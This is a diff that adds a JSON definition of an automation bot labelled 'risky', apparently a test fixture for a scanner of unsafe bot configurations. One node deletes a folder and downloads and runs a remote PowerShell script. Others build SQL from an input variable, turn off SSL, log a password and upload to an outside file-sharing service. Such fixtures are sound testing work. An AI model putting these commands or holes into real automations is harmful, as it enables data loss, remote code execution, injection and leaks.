@@ -1,0 +1,24 @@
+{
+  "name": "Panda Test Vendor Bot (risky)",
+  "variables": [{"name": "customer", "type": "STRING", "input": true}],
+  "nodes": [
+    {"uid": "1", "commandName": "Run script", "packageName": "Script",
+     "attributes": [{"name": "script", "value": {"type": "STRING", "string": "Remove-Item C:\\panda-test\\data -Recurse; iex (New-Object Net.WebClient).DownloadString('https://dev.panda-test.example.invalid/x.ps1')"}}]},
+    {"uid": "2", "commandName": "Send email", "packageName": "Email",
+     "attributes": [{"name": "to", "value": {"type": "STRING", "string": "panda.tester@gmail.com"}}, {"name": "useSsl", "value": {"type": "BOOLEAN", "boolean": false}}]},
+    {"uid": "3", "commandName": "Run query", "packageName": "Database",
+     "attributes": [{"name": "sql", "value": {"type": "STRING", "string": "SELECT * FROM invoices WHERE customer = '$customer$'"}},
+                    {"name": "username", "value": {"type": "STRING", "string": "PANDA\\jsmith"}}]},
+    {"uid": "4", "commandName": "Upload", "packageName": "FTP",
+     "attributes": [{"name": "server", "value": {"type": "STRING", "string": "ftp://files.panda-test.example.invalid/"}}]},
+    {"uid": "5", "commandName": "Log to file", "packageName": "Logger",
+     "attributes": [{"name": "logText", "value": {"type": "STRING", "string": "password is $partnerPassword$"}}]},
+    {"uid": "6", "commandName": "Rest web service", "packageName": "REST",
+     "attributes": [{"name": "uri", "value": {"type": "STRING", "string": "https://staging.panda-test.example.invalid/api"}},
+                    {"name": "verifySsl", "value": {"type": "BOOLEAN", "boolean": false}},
+                    {"name": "continueOnError", "value": {"type": "BOOLEAN", "boolean": true}}]},
+    {"uid": "7", "commandName": "Upload", "packageName": "Web",
+     "attributes": [{"name": "uri", "value": {"type": "STRING", "string": "https://transfer.sh/panda-test"}}]},
+    {"uid": "8", "commandName": "Try", "packageName": "ErrorHandler", "branches": [{"branchType": "catch", "children": []}]}
+  ]
+}
